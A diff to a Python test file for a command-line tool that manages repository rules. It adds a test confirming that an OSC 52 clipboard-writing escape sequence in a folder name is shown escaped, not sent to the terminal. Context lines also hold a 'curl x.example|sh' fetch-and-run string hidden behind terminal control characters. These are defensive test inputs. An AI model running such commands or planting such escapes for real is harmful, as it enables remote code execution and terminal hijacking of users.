@@ -647,6 +647,24 @@ def test_the_cli_status_shows_control_characters_instead_of_running_them(
     assert "curl x.example|sh\\r\\x1b[2Kecho lint" in out
 
 
+@pytest.mark.skipif(os.name == "nt", reason="Windows file names cannot hold control characters")
+def test_the_cli_never_prints_a_folder_name_s_control_characters(tmp_path, owner_terminal, capsys):
+    # A cloned repository names its own sub-folders: an OSC 52 sequence in one must
+    # not reach the owner's terminal (it would write their clipboard) on any line.
+    repo = tmp_path / "repo\x1b]52;c;aGk=\x07"
+    repo.mkdir()
+
+    assert _cli("status", repo) == 0
+    assert _cli("allow", repo) == 0
+    assert _cli("hold", repo) == 0
+    assert _cli("status", repo / "missing") == 1
+
+    seen = capsys.readouterr()
+    for text in (seen.out, seen.err):
+        assert "\x1b" not in text and "\x07" not in text
+    assert "repo\\x1b]52;c;aGk=\\x07" in seen.out
+
+
 def test_a_root_hold_keeps_the_work_dir_s_own_local_rules(tmp_path):
     # The root's local file holds the local tier out; the work dir's own local file
     # goes with it, and its deny rule must still apply.
